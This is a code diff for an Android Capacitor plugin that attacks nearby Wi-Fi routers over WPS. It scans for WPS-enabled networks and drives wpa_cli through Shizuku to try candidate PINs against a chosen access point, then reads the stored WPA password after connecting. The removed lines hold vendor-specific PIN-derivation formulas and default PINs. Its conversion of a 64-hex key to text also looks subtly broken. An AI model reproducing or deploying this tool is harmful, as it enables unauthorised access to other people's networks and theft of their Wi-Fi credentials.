@@ -1,72 +1,301 @@
 package com.wifilab.app;
 
+import android.Manifest;
+import android.content.Context;
+import android.net.wifi.ScanResult;
+import android.net.wifi.WifiManager;
+import com.getcapacitor.JSArray;
+import com.getcapacitor.JSObject;
+import com.getcapacitor.Plugin;
+import com.getcapacitor.PluginCall;
+import com.getcapacitor.PluginMethod;
+import com.getcapacitor.annotation.CapacitorPlugin;
+import com.getcapacitor.annotation.Permission;
 import java.util.ArrayList;
-import java.util.LinkedHashSet;
+import java.util.Comparator;
 import java.util.List;
 import java.util.Locale;
+import java.util.regex.Matcher;
+import java.util.regex.Pattern;
 
-public final class WpsPin {
+@CapacitorPlugin(
+  name = "Wps",
+  permissions = {
+    @Permission(alias = "nearby", strings = { "android.permission.NEARBY_WIFI_DEVICES" }),
+    @Permission(alias = "loc", strings = {
+      Manifest.permission.ACCESS_FINE_LOCATION,
+      Manifest.permission.ACCESS_COARSE_LOCATION
+    })
+  }
+)
+public class WpsPlugin extends Plugin {
 
-  private WpsPin(){}
+  private static final String[] CLI_PATHS = {
+    "wpa_cli", "/system/bin/wpa_cli", "/system/xbin/wpa_cli",
+    "/vendor/bin/wpa_cli", "/system_ext/bin/wpa_cli"
+  };
 
-  public static char checksum(String p7){
-    int sum = 0;
-    for (int i = 0; i < p7.length(); i++){
-      int d = p7.charAt(i) - '0';
-      sum += (i % 2 == 0) ? d * 3 : d;
+  private static final String[] SOCKET_DIRS = {
+    "/data/misc/wifi/sockets",
+    "/data/vendor/wifi/wpa/sockets",
+    "/data/vendor/wifi/sockets",
+    "/data/misc/wifi/wpa_supplicant"
+  };
+
+  private String cliPath;
+  private String suppDir;
+  private String suppIface;
+  private volatile boolean cancelled;
+
+  @Override
+  public void load(){ ShizukuHelper.install(); }
+
+  @Override
+  protected void handleOnDestroy(){ ShizukuHelper.uninstall(); }
+
+  private WifiManager wm(){
+    return (WifiManager) getContext().getApplicationContext().getSystemService(Context.WIFI_SERVICE);
+  }
+
+  private void log(String s){
+    JSObject o = new JSObject();
+    o.put("line", s);
+    getActivity().runOnUiThread(() -> notifyListeners("log", o));
+  }
+
+  private static void sleep(long ms){
+    try { Thread.sleep(ms); } catch (InterruptedException ignored) {}
+  }
+
+  private ShizukuHelper.R cli(String cmd, long timeout){
+    return ShizukuHelper.exec(cliPath + " -p '" + suppDir + "' -i '" + suppIface + "' " + cmd, timeout);
+  }
+
+  // ---------- status ----------
+  @PluginMethod
+  public void status(PluginCall call){
+    JSObject o = new JSObject();
+    o.put("running", ShizukuHelper.running());
+    o.put("granted", ShizukuHelper.granted());
+    o.put("cli", cliPath);
+    o.put("dir", suppDir);
+    o.put("iface", suppIface);
+    call.resolve(o);
+  }
+
+  @PluginMethod
+  public void requestScanPermission(PluginCall call){
+    requestPermissionForAlias("nearby", call, "permCb");
+  }
+
+  @com.getcapacitor.annotation.PermissionCallback
+  private void permCb(PluginCall call){
+    requestPermissionForAlias("loc", call, "permCb2");
+  }
+
+  @com.getcapacitor.annotation.PermissionCallback
+  private void permCb2(PluginCall call){ call.resolve(); }
+
+  // ---------- varredura ----------
+  @PluginMethod
+  public void scanWps(PluginCall call){
+    WifiManager m = wm();
+    if (m == null){ call.reject("WifiManager indisponivel"); return; }
+    m.startScan();
+    List<ScanResult> res;
+    try { res = m.getScanResults(); }
+    catch (Throwable t) { call.reject("scan falhou: " + t.getMessage()); return; }
+
+    List<ScanResult> hit = new ArrayList<>();
+    for (ScanResult s : res)
+      if (s.capabilities != null && s.capabilities.toUpperCase(Locale.US).contains("[WPS]"))
+        hit.add(s);
+    hit.sort(Comparator.comparingInt((ScanResult s) -> s.level).reversed());
+
+    JSArray arr = new JSArray();
+    for (ScanResult s : hit){
+      JSObject o = new JSObject();
+      o.put("ssid", s.SSID == null ? "" : s.SSID);
+      o.put("bssid", s.BSSID);
+      o.put("rssi", s.level);
+      o.put("frequency", s.frequency);
+      o.put("capabilities", s.capabilities);
+      arr.put(o);
     }
-    return (char) ('0' + (10 - sum % 10) % 10);
+    JSObject r = new JSObject();
+    r.put("networks", arr);
+    r.put("total", res.size());
+    call.resolve(r);
   }
 
-  public static String complete(String p7){
-    return p7 + checksum(p7);
+  @PluginMethod
+  public void candidates(PluginCall call){
+    String bssid = call.getString("bssid");
+    String ssid = call.getString("ssid", "");
+    if (bssid == null){ call.reject("bssid obrigatorio"); return; }
+    JSArray arr = new JSArray();
+    for (String p : WpsPin.candidates(bssid, ssid)) arr.put(p);
+    JSObject r = new JSObject();
+    r.put("pins", arr);
+    call.resolve(r);
   }
 
-  private static String pad7(long v){
-    String s = Long.toString(v);
-    while (s.length() < 7) s = "0" + s;
-    return s.substring(s.length() - 7);
-  }
+  // ---------- supplicant ----------
+  private boolean bindSupplicant(){
+    suppDir = null;
+    suppIface = null;
+    if (!ShizukuHelper.granted()) return false;
 
-  public static List<String> candidates(String bssid, String ssid){
-    LinkedHashSet<String> out = new LinkedHashSet<>();
-    String up = bssid == null ? "" : bssid.toUpperCase(Locale.US);
-    String s = ssid == null ? "" : ssid;
-    String sl = s.toLowerCase(Locale.US);
+    for (String c : CLI_PATHS){
+      ShizukuHelper.R r = ShizukuHelper.exec("test -x '" + c + "' && echo ok", 5000);
+      if (r.ok() && r.out.contains("ok")) { cliPath = c; break; }
+    }
+    if (cliPath == null) return false;
 
-    if (up.startsWith("00:1E:58") || sl.startsWith("d-link")){
-      String[] parts = up.split(":");
-      if (parts.length == 6){
-        try {
-          long n = ((Long.parseLong(parts[3], 16) << 16)
-                  | (Long.parseLong(parts[4], 16) << 8)
-                  | Long.parseLong(parts[5], 16)) % 10_000_000L;
-          out.add(complete(pad7(n)));
-        } catch (NumberFormatException ignored) {}
+    for (String d : SOCKET_DIRS){
+      ShizukuHelper.R ls = ShizukuHelper.exec("ls '" + d + "' 2>/dev/null", 6000);
+      if (!ls.ok()) continue;
+      for (String raw : ls.out.split("\n")){
+        String name = raw.trim();
+        if (!name.matches("^wlan\\d+.*")) continue;
+        suppDir = d;
+        suppIface = name;
+        ShizukuHelper.R pong = cli("ping", 6000);
+        if (pong.out.contains("PONG")) return true;
+        suppDir = null;
+        suppIface = null;
       }
     }
+    return false;
+  }
 
-    if (sl.startsWith("belkin")){
-      String alpha = "0123456789ABCDEFGHIJKLMNOPQRSTUVWXYZ";
-      long v = 0;
-      for (char c : s.toUpperCase(Locale.US).toCharArray()){
-        int i = alpha.indexOf(c);
-        if (i >= 0) v = (v + i) * 10;
+  // ---------- esquecer rede atual ----------
+  @PluginMethod
+  public void forgetCurrent(PluginCall call){
+    getBridge().executeOnMainThread(() -> new Thread(() -> {
+      String st = ShizukuHelper.exec("cmd wifi status", 12000).out;
+      Matcher m = Pattern.compile("SSID:\\s*\"?([^\"\\n]+)\"?").matcher(st);
+      if (!m.find()){ call.reject("nao achei rede conectada"); return; }
+      String ssid = m.group(1).trim();
+
+      String nets = ShizukuHelper.exec("cmd wifi list-networks", 12000).out;
+      String id = null;
+      for (String line : nets.split("\n")){
+        if (!line.contains(ssid)) continue;
+        Matcher n = Pattern.compile("(\\d+)").matcher(line);
+        if (n.find()) { id = n.group(1); break; }
       }
-      out.add(complete(pad7((v / 10) % 10_000_000L)));
-    }
+      if (id == null){ call.reject("nao achei o id da rede " + ssid); return; }
 
-    if (s.toUpperCase(Locale.US).matches("^(ARV|HUAWEI|HG|E5573|B315).*")){
-      StringBuilder dg = new StringBuilder();
-      for (char c : s.toCharArray()) if (Character.isDigit(c)) dg.append(c);
-      if (dg.length() >= 7) out.add(complete(dg.substring(dg.length() - 7)));
-    }
+      ShizukuHelper.R r = ShizukuHelper.exec("cmd wifi forget-network " + id, 12000);
+      if (!r.ok()){ call.reject("forget falhou: " + r.text()); return; }
+      JSObject o = new JSObject();
+      o.put("ssid", ssid);
+      o.put("out", r.text());
+      call.resolve(o);
+    }).start());
+  }
 
-    out.add("12345670");
-    out.add("00000000");
-    out.add("11111111");
-    out.add("12345678");
-    out.add("87654321");
-    return new ArrayList<>(out);
+  @PluginMethod
+  public void cancel(PluginCall call){
+    cancelled = true;
+    call.resolve();
+  }
+
+  // ---------- ataque ----------
+  @PluginMethod
+  public void attack(PluginCall call){
+    final String bssid = call.getString("bssid");
+    final String ssid = call.getString("ssid", "");
+    if (bssid == null){ call.reject("bssid obrigatorio"); return; }
+    getBridge().executeOnMainThread(() -> new Thread(() -> runAttack(call, bssid, ssid)).start());
+  }
+
+  private void runAttack(PluginCall call, String bssid, String ssid){
+    cancelled = false;
+    if (!ShizukuHelper.granted()){ call.reject("shizuku sem permissao"); return; }
+    if (!bindSupplicant()){ call.reject("wpa_cli nao disponivel neste aparelho"); return; }
+
+    log("supplicant: " + suppDir + " / " + suppIface);
+    cli("wps_cancel", 8000);
+    sleep(800);
+
+    List<String> pins = WpsPin.candidates(bssid, ssid);
+    log(pins.size() + " PINs candidatos");
+    long deadline = System.currentTimeMillis() + 12L * 60_000L;
+
+    for (int i = 0; i < pins.size(); i++){
+      if (cancelled){ call.reject("cancelado"); return; }
+      if (System.currentTimeMillis() > deadline){ call.reject("tempo esgotado"); return; }
+
+      String pin = pins.get(i);
+      log("[" + (i + 1) + "/" + pins.size() + "] PIN " + pin);
+      ShizukuHelper.R r = cli("wps_pin " + bssid + " " + pin, 12000);
+      if (!r.out.contains("OK")){ log("  recusado: " + r.text()); continue; }
+
+      String state = "timeout";
+      for (int t = 0; t < 22; t++){
+        sleep(1500);
+        if (cancelled) break;
+        String st = cli("status", 6000).out;
+        if (st.contains("wpa_state=COMPLETED")) { state = "ok"; break; }
+        if (st.contains("WPS_FAIL") || st.contains("WPS_TIMEOUT")) { state = "fail"; break; }
+      }
+
+      if ("ok".equals(state)){
+        log("  conectado, lendo chave");
+        String psk = readKey(bssid);
+        if (psk != null){
+          cli("save_config", 8000);
+          JSObject res = new JSObject();
+          res.put("ssid", ssid);
+          res.put("bssid", bssid);
+          res.put("psk", psk);
+          res.put("pin", pin);
+          call.resolve(res);
+          return;
+        }
+        log("  conectou mas a chave nao foi lida");
+      } else {
+        log("  " + state);
+      }
+
+      cli("wps_cancel", 8000);
+      sleep(1200);
+    }
+    call.reject("nenhum PIN funcionou");
+  }
+
+  private String readKey(String bssid){
+    String nets = cli("list_networks", 10000).out;
+    String id = null;
+    for (String line : nets.split("\n")){
+      if (!line.toLowerCase(Locale.US).contains(bssid.toLowerCase(Locale.US))) continue;
+      String head = line.split("\t")[0].trim();
+      if (head.matches("\\d+")) { id = head; break; }
+    }
+    if (id == null) return null;
+
+    cli("enable_network " + id, 8000);
+    cli("select_network " + id, 8000);
+    sleep(2500);
+
+    for (String f : new String[]{ "psk", "sae_password" }){
+      String raw = cli("get_network " + id + " " + f, 8000).out;
+      int idx = raw.indexOf(f + "=");
+      if (idx < 0) continue;
+      String v = raw.substring(idx + f.length() + 1).trim().replace("\"", "");
+      if (v.isEmpty() || v.equals("<none>")) continue;
+      if (v.matches("[0-9a-fA-F]{64}")) return hexToAscii(v);
+      return v;
+    }
+    return null;
+  }
+
+  private static String hexToAscii(String hex){
+    StringBuilder sb = new StringBuilder();
+    for (int i = 0; i < hex.length(); i += 2)
+      sb.append((char) Integer.parseInt(hex.substring(i, i + 2), 16));
+    return sb.toString();
   }
 }
